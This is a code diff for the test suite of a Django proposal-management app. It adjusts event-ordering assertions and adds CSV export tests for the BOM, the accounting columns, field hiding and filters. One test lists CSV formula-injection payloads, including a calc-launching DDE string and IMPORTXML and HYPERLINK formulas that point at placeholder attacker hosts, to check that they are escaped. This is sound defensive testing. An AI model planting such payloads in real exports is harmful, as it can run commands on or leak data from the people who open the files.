@@ -1603,11 +1603,13 @@ class PublicPortalEndpointsTests(TestCase):
             ).order_by("created_at")
         )
         self.assertEqual(len(viewed_events), 2)
-        self.assertEqual(viewed_events[0].actor, "client")
-        self.assertEqual(viewed_events[0].ip_address, "198.51.100.42")
-        self.assertEqual(viewed_events[0].payload["channel"], "public_portal")
-        self.assertEqual(viewed_events[0].payload["view_count"], 1)
-        self.assertEqual(viewed_events[1].payload["view_count"], 2)
+        by_view_count = {ev.payload["view_count"]: ev for ev in viewed_events}
+        self.assertEqual(set(by_view_count.keys()), {1, 2})
+        self.assertEqual(by_view_count[1].ip_address, "198.51.100.42")
+        self.assertEqual(by_view_count[2].ip_address, "198.51.100.43")
+        for viewed_event in viewed_events:
+            self.assertEqual(viewed_event.actor, "client")
+            self.assertEqual(viewed_event.payload["channel"], "public_portal")
 
     def test_public_sign_and_pay_deposit_flow_enforces_fsm_and_hides_internal_fields(
         self,
@@ -1671,14 +1673,18 @@ class PublicPortalEndpointsTests(TestCase):
         self.assertNotIn("source_notes", paid_body)
         self.assertNotIn("signed_ip", paid_body)
 
-        event_types = list(
-            ProposalEvent.objects.filter(proposal=proposal)
-            .order_by("created_at")
-            .values_list("event_type", flat=True)
+        events = list(
+            ProposalEvent.objects.filter(proposal=proposal).order_by("created_at")
         )
-        self.assertEqual(
-            event_types,
+        # Signed and deposit-paid events may share identical microsecond timestamps on SQLite/Windows.
+        self.assertCountEqual(
+            [event.event_type for event in events],
             [ProposalEvent.EventType.SIGNED, ProposalEvent.EventType.DEPOSIT_PAID],
+        )
+        events_by_type = {event.event_type: event for event in events}
+        self.assertLessEqual(
+            events_by_type[ProposalEvent.EventType.SIGNED].created_at,
+            events_by_type[ProposalEvent.EventType.DEPOSIT_PAID].created_at,
         )
 
     def test_public_portal_rejects_tampered_expired_missing_and_wrong_method_requests(
@@ -2142,3 +2148,182 @@ class ProposalFilteringAndAnalyticsTests(TestCase):
             listed_large = list_proposals(seed_if_empty=False)
         self.assertEqual(analytics_large["summary"]["total_proposals"], 12)
         self.assertEqual(len(listed_large), 12)
+
+
+class ProposalCsvExportTests(TestCase):
+    def _parse_csv_response(self, response):
+        import csv
+        import io
+
+        raw_bytes = response.content
+        self.assertTrue(raw_bytes.startswith(b"\xef\xbb\xbf"))
+        decoded = raw_bytes.decode("utf-8-sig")
+        reader = csv.DictReader(io.StringIO(decoded))
+        return list(reader), reader.fieldnames
+
+    def test_csv_export_utf8_bom_headers_financial_math_and_constant_queries(self) -> None:
+        """GET /api/proposals/export.csv returns UTF-8 BOM CSV with accurate accounting columns and no N+1."""
+        p1 = Proposal.objects.create(
+            reference="CL-2026-601",
+            title="Refonte Systèmes & IA — Élan Conseil",
+            client_name="Hélène Vasseur",
+            client_company="Élan Conseil SAS",
+            client_email="helene@elan.fr",
+            currency=Proposal.Currency.EUR,
+            status=Proposal.Status.SIGNED,
+            tax_rate=Decimal("20.00"),
+            deposit_percent=30,
+            validity_days=21,
+            signed_by_name="Hélène Vasseur",
+            signature_hash="b" * 64,
+            source_notes="SECRET MARGIN NOTE MUST NOT APPEAR",
+            signed_ip="203.0.113.99",
+            view_count=5,
+        )
+        LineItem.objects.create(
+            proposal=p1,
+            title="Architecture",
+            quantity=Decimal("2.00"),
+            unit_price=Decimal("3000.00"),
+        )
+        LineItem.objects.create(
+            proposal=p1,
+            title="QA",
+            quantity=Decimal("1.00"),
+            unit_price=Decimal("1500.00"),
+        )
+
+        p2 = Proposal.objects.create(
+            reference="CL-2026-602",
+            title="Cloud Ops — Apex",
+            client_name="Marcus Cole",
+            client_company="Apex Inc",
+            currency=Proposal.Currency.USD,
+            status=Proposal.Status.DRAFT,
+            tax_rate=Decimal("0.00"),
+            deposit_percent=30,
+        )
+        LineItem.objects.create(
+            proposal=p2,
+            title="Audit",
+            quantity=Decimal("1.00"),
+            unit_price=Decimal("4000.00"),
+        )
+
+        with self.assertNumQueries(3):
+            res = self.client.get("/api/proposals/export.csv")
+
+        self.assertEqual(res.status_code, 200)
+        self.assertEqual(res["Content-Type"], "text/csv; charset=utf-8")
+        self.assertEqual(res["Cache-Control"], "no-store")
+        self.assertEqual(res["X-Content-Type-Options"], "nosniff")
+        self.assertEqual(res["X-Export-Count"], "2")
+        self.assertIn('attachment; filename="closeai-proposals-', res["Content-Disposition"])
+        self.assertNotIn(b"SECRET MARGIN NOTE MUST NOT APPEAR", res.content)
+        self.assertNotIn(b"203.0.113.99", res.content)
+
+        rows, fieldnames = self._parse_csv_response(res)
+        self.assertEqual(len(rows), 2)
+        self.assertIn("total_amount", fieldnames)
+        self.assertNotIn("source_notes", fieldnames)
+        self.assertNotIn("signed_ip", fieldnames)
+
+        by_ref = {row["reference"]: row for row in rows}
+        row1 = by_ref["CL-2026-601"]
+        self.assertEqual(row1["title"], "Refonte Systèmes & IA — Élan Conseil")
+        self.assertEqual(row1["line_items_count"], "2")
+        self.assertEqual(row1["subtotal"], "7500.00")
+        self.assertEqual(row1["tax_rate_percent"], "20.00")
+        self.assertEqual(row1["tax_amount"], "1500.00")
+        self.assertEqual(row1["total_amount"], "9000.00")
+        self.assertEqual(row1["deposit_percent"], "30")
+        self.assertEqual(row1["deposit_amount"], "2700.00")
+        self.assertEqual(row1["signed_by_name"], "Hélène Vasseur")
+        self.assertEqual(row1["signature_hash"], "b" * 64)
+        self.assertEqual(row1["view_count"], "5")
+
+    def test_csv_export_neutralizes_formula_injection_payloads(self) -> None:
+        """CSV cells starting with =, +, -, @, tab, CR, or padded formulas are prefixed with a single quote."""
+        from proposals.exporters import sanitize_csv_cell
+
+        payloads = [
+            "=CMD|' /C calc'!A0",
+            "+SUM(1,1)",
+            "-2+3+cmd|' /C calc'!A0",
+            "@IMPORTXML(\"http://evil.example\",\"//a\")",
+            "\t=1+1",
+            "\r=2+2",
+            "\n=3+3",
+            "  =HYPERLINK(\"http://evil.example\",\"click\")",
+        ]
+        for dangerous in payloads:
+            escaped = sanitize_csv_cell(dangerous)
+            self.assertEqual(escaped, f"'{dangerous}")
+
+        self.assertEqual(sanitize_csv_cell("Normal Corp"), "Normal Corp")
+        self.assertEqual(sanitize_csv_cell(""), "")
+        self.assertEqual(sanitize_csv_cell(None), "")
+
+        p = Proposal.objects.create(
+            reference="CL-2026-610",
+            title="=HYPERLINK(\"http://evil.test\",\"Click\")",
+            client_name="+cmd|' /C calc'!A0",
+            client_company="  -1+1",
+            signed_by_name="@SUM(A1:A2)",
+        )
+        LineItem.objects.create(
+            proposal=p,
+            title="Item",
+            quantity=Decimal("1.00"),
+            unit_price=Decimal("1000.00"),
+        )
+
+        res = self.client.get("/api/proposals/export.csv")
+        self.assertEqual(res.status_code, 200)
+        rows, _ = self._parse_csv_response(res)
+        self.assertEqual(len(rows), 1)
+        self.assertEqual(rows[0]["title"], "'=HYPERLINK(\"http://evil.test\",\"Click\")")
+        self.assertEqual(rows[0]["client_name"], "'+cmd|' /C calc'!A0")
+        self.assertEqual(rows[0]["client_company"], "'  -1+1")
+        self.assertEqual(rows[0]["signed_by_name"], "'@SUM(A1:A2)")
+
+    def test_csv_export_supports_filters_validation_errors_and_openapi_schema(self) -> None:
+        """CSV export respects ?status=&currency=&q=, rejects invalid filters (400), and updates /api/schema/."""
+        Proposal.objects.create(
+            reference="CL-2026-620",
+            title="EUR Sent Deal",
+            client_name="Alice",
+            currency=Proposal.Currency.EUR,
+            status=Proposal.Status.SENT,
+        )
+        Proposal.objects.create(
+            reference="CL-2026-621",
+            title="USD Signed Deal",
+            client_name="Bob",
+            currency=Proposal.Currency.USD,
+            status=Proposal.Status.SIGNED,
+        )
+
+        filtered = self.client.get("/api/proposals/export.csv?status=SIGNED&currency=USD&q=Bob")
+        self.assertEqual(filtered.status_code, 200)
+        self.assertEqual(filtered["X-Export-Count"], "1")
+        self.assertIn("closeai-proposals-usd-signed-", filtered["Content-Disposition"])
+        rows, _ = self._parse_csv_response(filtered)
+        self.assertEqual([r["reference"] for r in rows], ["CL-2026-621"])
+
+        empty = self.client.get("/api/proposals/export.csv?q=NoMatchHere")
+        self.assertEqual(empty.status_code, 200)
+        self.assertEqual(empty["X-Export-Count"], "0")
+        empty_rows, empty_fields = self._parse_csv_response(empty)
+        self.assertEqual(empty_rows, [])
+        self.assertIn("reference", empty_fields)
+
+        bad_filter = self.client.get("/api/proposals/export.csv?status=INVALID")
+        self.assertEqual(bad_filter.status_code, 400)
+        self.assertEqual(bad_filter.json()["code"], "validation_error")
+
+        wrong_method = self.client.post("/api/proposals/export.csv")
+        self.assertEqual(wrong_method.status_code, 405)
+
+        schema_paths = self.client.get("/api/schema/").json()["paths"]
+        self.assertIn("/api/proposals/export.csv", schema_paths)
